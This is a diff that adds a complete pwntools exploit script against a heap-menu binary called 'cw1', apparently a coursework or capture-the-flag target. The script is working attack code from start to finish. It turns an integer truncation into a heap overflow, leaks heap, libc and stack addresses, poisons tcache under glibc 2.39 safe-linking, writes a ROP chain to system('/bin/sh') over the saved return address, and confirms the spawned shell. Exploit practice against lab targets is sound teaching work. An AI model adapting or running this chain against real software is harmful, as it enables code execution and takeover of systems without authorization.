@@ -1,0 +1,407 @@
+#!/usr/bin/env python3
+"""
+CW1 Heap Exploit - Pwntools Style
+===================================
+Vulnerability: Integer truncation in draft_copy() (int32 → int16)
+              causes heap overflow when negative/large copy size is used.
+
+Technique: Tcache poisoning via heap overflow → ROP chain on stack
+
+Target: cw1 binary running in Docker (Ubuntu 24.04, glibc 2.39)
+
+Usage:
+    python3 exploit_final.py                  # Remote (Docker on localhost:1337)
+    python3 exploit_final.py LOCAL            # Local process
+    python3 exploit_final.py HOST=x PORT=y   # Custom remote target
+    python3 exploit_final.py GDB             # Debug with GDB
+"""
+from pwn import *
+
+# ═══════════════════════════════════════════════════════════════
+# CONFIGURATION
+# ═══════════════════════════════════════════════════════════════
+context.arch = "amd64"
+context.log_level = "info"
+
+EXE_PATH  = "./cw1"
+LIBC_PATH = "./ubuntu-24.04-libc.so.6"
+HOST = args.HOST or "127.0.0.1"
+PORT = int(args.PORT or 1337)
+MAX_TRIES = int(args.TRIES or 16)
+
+# Glibc 2.39 (Ubuntu 24.04) offsets
+UNSORTED_BIN_OFF = 0x203b20  # main_arena + 0x60 (unsorted bin fd/bk)
+ENVIRON_TO_RIP   = 0x130     # environ value - saved RIP offset on stack
+
+# Load binaries
+elf  = context.binary = ELF(EXE_PATH, checksec=True)
+libc = ELF(LIBC_PATH, checksec=False)
+
+# ═══════════════════════════════════════════════════════════════
+# CONNECTION
+# ═══════════════════════════════════════════════════════════════
+def conn():
+    if args.GDB:
+        return gdb.debug([elf.path], gdbscript="continue")
+    elif args.LOCAL:
+        return process([elf.path])
+    else:
+        return remote(HOST, PORT)
+
+# ═══════════════════════════════════════════════════════════════
+# MENU HELPERS
+# ═══════════════════════════════════════════════════════════════
+def add(p, idx, size, data, copy_bytes=None):
+    """Allocate a draft. copy_bytes=None means copy all."""
+    p.recvuntil(b'Choice > ', timeout=5)
+    p.sendline(b'1')
+    p.recvuntil(b'(0-')
+    p.sendline(str(idx).encode())
+    p.recvuntil(b'size for draft: ')
+    p.sendline(str(size).encode())
+    p.recvuntil(b'finish):')
+    # Send data terminated by double newline
+    if isinstance(data, str):
+        data = data.encode()
+    p.send(data + b'\n\n')
+    p.recvuntil(b'bytes)')
+    if copy_bytes is None:
+        p.sendline(b'0')  # copy all
+    else:
+        p.sendline(f'{copy_bytes}byte'.encode())
+
+def view(p, idx):
+    """View a draft, returns raw content bytes."""
+    p.recvuntil(b'Choice > ', timeout=5)
+    p.sendline(b'2')
+    p.recvuntil(b'Index: ')
+    p.sendline(str(idx).encode())
+    return p.recvuntil(b'Main Menu')
+
+def delete(p, idx):
+    """Free a draft."""
+    p.recvuntil(b'Choice > ', timeout=5)
+    p.sendline(b'3')
+    p.recvuntil(b'Index: ')
+    p.sendline(str(idx).encode())
+
+def edit(p, idx, data, overflow_bytes):
+    """Edit a draft with overflow. Uses integer truncation bug.
+    overflow_bytes = actual number of bytes to copy (will be truncated to uint16)."""
+    p.recvuntil(b'Choice > ', timeout=5)
+    p.sendline(b'4')
+    p.recvuntil(b'Index: ')
+    p.sendline(str(idx).encode())
+    p.recvuntil(b'finish):')
+    if isinstance(data, str):
+        data = data.encode()
+    p.send(data + b'\n\n')
+    p.recvuntil(b'bytes)')
+    # Trigger integer truncation: value wraps around uint16
+    # e.g., to copy 0x120 bytes: send (0x120 - 0x10000) = -65152
+    # The int32 is negative, but truncated to uint16 gives 0x120
+    selector = f'{overflow_bytes - 0x10000}byte'
+    p.sendline(selector.encode())
+
+def do_exit(p):
+    """Send exit command to trigger return from main."""
+    p.recvuntil(b'Choice > ', timeout=5)
+    p.sendline(b'5')
+
+# ═══════════════════════════════════════════════════════════════
+# LEAK EXTRACTION
+# ═══════════════════════════════════════════════════════════════
+def extract_content(raw):
+    """Extract displayed content from the view output (handles TUI box drawing)."""
+    cells = []
+    seen = False
+    for line in raw.split(b'\n'):
+        if b'Draft Content' in line:
+            seen = True
+            continue
+        if not seen:
+            continue
+        if b'\xe2\x94\x94' in line:  # └ bottom border
+            break
+        if b'\x1b[0m ' in line and b'\x1b[34m' in line:
+            cell = line.split(b'\x1b[0m ', 1)[1].rsplit(b'\x1b[34m', 1)[0]
+            cells.append(cell.rstrip(b' '))
+    return b'\n'.join(cells)
+
+def safe_link_encode(ptr, chunk_addr):
+    """Glibc safe-linking: mangle fd pointer for tcache.
+    stored_fd = target_ptr ^ (chunk_user_addr >> 12)"""
+    return ptr ^ (chunk_addr >> 12)
+
+# ═══════════════════════════════════════════════════════════════
+# HEAP TRACKING
+# ═══════════════════════════════════════════════════════════════
+def chunk_size(req):
+    """Actual malloc chunk size from requested size."""
+    return max(0x20, (req + 8 + 0xf) & ~0xf)
+
+class Heap:
+    """Simple heap model to predict chunk addresses."""
+    def __init__(self, base):
+        self.base = base
+        self.top = base + 0x290  # after tcache_perthread_struct
+        self.tcache = {}
+        self.unsorted = []
+
+    def alloc(self, req):
+        sz = chunk_size(req)
+        # Check tcache first
+        if self.tcache.get(sz):
+            return self.tcache[sz].pop()
+        # Check unsorted
+        for i, (addr, s) in enumerate(self.unsorted):
+            if s == sz:
+                self.unsorted.pop(i)
+                return addr
+        # Top chunk
+        addr = self.top
+        self.top += sz
+        return addr
+
+    def free(self, chunk, req):
+        sz = chunk_size(req)
+        if sz > 0x410:
+            self.unsorted.append((chunk, sz))
+        else:
+            self.tcache.setdefault(sz, []).append(chunk)
+
+    def user_data(self, chunk):
+        return chunk + 0x10
+
+# ═══════════════════════════════════════════════════════════════
+# TCACHE POISON PRIMITIVE
+# ═══════════════════════════════════════════════════════════════
+def tcache_poison(p, heap, req, slots, target):
+    """
+    Poison tcache[chunk_size(req)] so next-next malloc returns `target`.
+    
+    Uses 3 slots: src (overflow source), v1, v2 (victims).
+    Steps:
+      1. Allocate src, v1, v2 contiguously
+      2. Free v2, then v1 → tcache: v1 → v2
+      3. Overflow from src into freed v1's fd → v1.fd = safe_link(target)
+      4. Next malloc(req) returns v1, then next returns target
+    """
+    src, v1, v2 = slots
+    cs = chunk_size(req)
+
+    # Allocate 3 contiguous chunks
+    a = heap.alloc(req)
+    add(p, src, req, b'S' * 8, 8)
+
+    b = heap.alloc(req)
+    add(p, v1, req, b'1' * 8, 8)
+
+    c = heap.alloc(req)
+    add(p, v2, req, b'2' * 8, 8)
+
+    # Verify contiguous layout
+    assert b == a + cs and c == b + cs, \
+        f"Chunks not contiguous: a={a:#x} b={b:#x} c={c:#x} cs={cs:#x}"
+
+    # Free v2 then v1 → tcache[cs]: v1 → v2 (count=2)
+    delete(p, v2); heap.free(c, req)
+    delete(p, v1); heap.free(b, req)
+
+    # Build overflow payload: overwrite freed v1's fd with mangled target
+    mangled_fd = safe_link_encode(target, heap.user_data(b))
+    payload = flat({
+        0:      b'X' * (cs - 8),       # fill src up to v1's prev_size
+        cs - 8: p64(cs | 1),           # v1's size field (PREV_INUSE set)
+        cs:     p64(mangled_fd),       # v1's fd → target (mangled)
+    })
+
+    # Check for bad bytes (double newline would terminate input early)
+    if b'\n\n' in payload:
+        raise Exception("Payload contains \\n\\n - retry needed")
+
+    log.info(f"  tcache poison: chunk={heap.user_data(b):#x} → target={target:#x}")
+
+    # Overflow from src into v1's metadata
+    edit(p, src, payload, len(payload))
+
+    # Mark tcache as consumed for our model
+    heap.tcache[cs] = []
+
+# ═══════════════════════════════════════════════════════════════
+# MAIN EXPLOIT
+# ═══════════════════════════════════════════════════════════════
+def exploit(p):
+    """
+    Full exploit chain:
+      Phase 1: Leak heap base (safe-linking oracle)
+      Phase 2: Leak libc base (unsorted bin fd)
+      Phase 3: Leak stack address (environ pointer)
+      Phase 4: Write ROP chain to stack (tcache poison)
+      Phase 5: Trigger shell (exit → main returns → ROP)
+    """
+
+    # ─── PHASE 1: Heap Base Leak ──────────────────────────────
+    log.info("Phase 1: Leaking heap base via safe-linking...")
+
+    # Allocate 3 small chunks
+    add(p, 0, 0x18, b'R' * 0x18, 0x18)
+    add(p, 1, 0x18, b'V' * 0x18, 0x18)
+    add(p, 2, 0x18, b'G' * 0x18, 0x18)
+
+    # Free idx1 → its fd gets safe-link encoded value
+    delete(p, 1)
+
+    # Overflow from idx0 to read into freed idx1's user data
+    edit(p, 0, b'A' * 0x20, 0x20)
+    raw = extract_content(view(p, 0))
+
+    if not raw.startswith(b'A' * 0x20):
+        raise Exception("Heap leak: pattern mismatch")
+
+    # The leaked fd = 0 ^ (chunk_addr >> 12) = chunk_addr >> 12
+    # (first free in tcache bin has fd=0 before mangling, so stored = 0 ^ (addr>>12))
+    leak_val = u64(raw[0x20:0x26].ljust(8, b'\x00'))
+    heap_base = leak_val << 12
+
+    if not (0x10000000000 <= heap_base < 0x800000000000):
+        raise Exception(f"Heap leak: bad range {heap_base:#x}")
+
+    # Restore idx1's chunk header so heap stays consistent
+    edit(p, 0, b'A' * 0x18 + p64(0x21), 0x20)
+
+    log.success(f"Heap base: {heap_base:#x}")
+
+    # Initialize heap model
+    heap = Heap(heap_base)
+    for _ in range(3):
+        heap.alloc(0x18)
+    heap.free(heap_base + 0x2b0, 0x18)  # account for freed idx1
+
+    # ─── PHASE 2: Libc Base Leak ──────────────────────────────
+    log.info("Phase 2: Leaking libc via unsorted bin...")
+
+    # Allocate a large chunk (> tcache max 0x410) → goes to unsorted on free
+    add(p, 3, 0x500, b'B' * 8, 8)
+    big = heap.alloc(0x500)
+
+    # Guard chunk to prevent top-chunk consolidation
+    add(p, 4, 0x88, b'g', 1)
+    heap.alloc(0x88)
+
+    # Free the big chunk → unsorted bin → fd/bk = &main_arena.bins[0]
+    delete(p, 3)
+    heap.free(big, 0x500)
+
+    # Re-allocate same size → gets chunk back, fd/bk still in user data as stale bytes
+    add(p, 5, 0x500, b'\x01', 1)  # write 1 byte (clobbers first byte of fd)
+    heap.alloc(0x500)
+
+    raw = extract_content(view(p, 5))
+    if len(raw) < 6:
+        raise Exception("Libc leak: content too short")
+
+    # Reconstruct fd: first byte was clobbered, restore from known offset
+    fd_bytes = bytearray(raw[:6])
+    fd_bytes[0] = UNSORTED_BIN_OFF & 0xFF  # restore LSB
+    libc.address = u64(bytes(fd_bytes).ljust(8, b'\x00')) - UNSORTED_BIN_OFF
+
+    if libc.address & 0xFFF or (libc.address >> 44) != 7:
+        raise Exception(f"Libc leak: invalid {libc.address:#x}")
+
+    log.success(f"Libc base: {libc.address:#x}")
+    log.success(f"  system:  {libc.sym.system:#x}")
+    log.success(f"  /bin/sh: {next(libc.search(b'/bin/sh')):#x}")
+
+    # ─── PHASE 3: Stack Leak via environ ──────────────────────
+    log.info("Phase 3: Leaking stack via __environ...")
+
+    # Poison tcache to allocate a chunk overlapping libc's environ pointer
+    # Read environ value = stack address
+    tcache_poison(p, heap, 0x88, (6, 7, 8), libc.sym.environ - 0x18)
+
+    # First alloc from poisoned tcache → returns old v1 chunk
+    add(p, 9, 0x88, b'd' * 8, 8)
+    # Second alloc → returns environ - 0x18 (our target!)
+    add(p, 10, 0x88, b'\xff' * 0x18, 0x18)
+
+    raw = extract_content(view(p, 10))
+    if not raw.startswith(b'\xff' * 0x18):
+        raise Exception("Environ leak: pattern mismatch")
+
+    # Bytes at offset 0x18 = environ value (stack pointer)
+    environ_val = u64(raw[0x18:0x1e].ljust(8, b'\x00'))
+    if (environ_val >> 44) != 7:
+        raise Exception(f"Environ leak: bad range {environ_val:#x}")
+
+    saved_rip = environ_val - ENVIRON_TO_RIP
+
+    # Verify 16-byte alignment for ROP
+    if (saved_rip - 8) % 16:
+        raise Exception(f"RIP alignment issue: {saved_rip:#x}")
+
+    log.success(f"environ:   {environ_val:#x}")
+    log.success(f"saved RIP: {saved_rip:#x}")
+
+    # ─── PHASE 4: ROP Chain → Stack ──────────────────────────
+    log.info("Phase 4: Writing ROP chain to stack...")
+
+    binsh = next(libc.search(b'/bin/sh\x00'))
+
+    # Build ROP: ret (alignment) → pop rdi; ret → /bin/sh → system
+    rop = ROP(libc)
+    rop.raw(rop.find_gadget(['ret'])[0])       # stack alignment
+    rop.call(libc.sym.system, [binsh])
+    chain = rop.chain()
+
+    log.info(f"  ROP: ret | pop rdi | /bin/sh | system ({len(chain)} bytes)")
+
+    # Payload: 8 bytes padding + ROP chain (overwrites saved RIP at offset 8)
+    payload = flat({0: b'\xff' * 8, 8: chain})
+
+    # Poison tcache to get allocation at saved_rip - 8
+    tcache_poison(p, heap, 0x108, (11, 12, 13), saved_rip - 8)
+
+    # First alloc → consumes old v1
+    add(p, 14, 0x108, b'e' * 8, 8)
+    # Second alloc → lands on saved_rip - 8, writes ROP chain!
+    add(p, 1, 0x108, payload, len(payload))
+
+    log.success("ROP chain written to stack!")
+
+    # ─── PHASE 5: Trigger Shell ───────────────────────────────
+    log.info("Phase 5: Triggering shell (exit → main returns → ROP executes)...")
+
+    do_exit(p)  # main() returns → saved RIP = our ROP chain → system("/bin/sh")
+
+    # Verify shell
+    sleep(0.3)
+    p.sendline(b'echo PWN3D_$(id)')
+    response = p.recvuntil(b'PWN3D_', timeout=5)
+    if b'PWN3D_' not in response:
+        raise Exception("Shell not spawned")
+
+    log.success("Got shell!")
+    return True
+
+# ═══════════════════════════════════════════════════════════════
+# DRIVER WITH RETRY LOGIC
+# ═══════════════════════════════════════════════════════════════
+def main():
+    for attempt in range(1, MAX_TRIES + 1):
+        p = conn()
+        try:
+            exploit(p)
+            log.success(f"Exploit succeeded on attempt {attempt}")
+            p.interactive()
+            return
+        except Exception as e:
+            log.warning(f"Attempt {attempt}/{MAX_TRIES} failed: {e}")
+            p.close()
+            if args.GDB:
+                break
+
+    log.failure(f"All {MAX_TRIES} attempts exhausted")
+
+if __name__ == '__main__':
+    main()
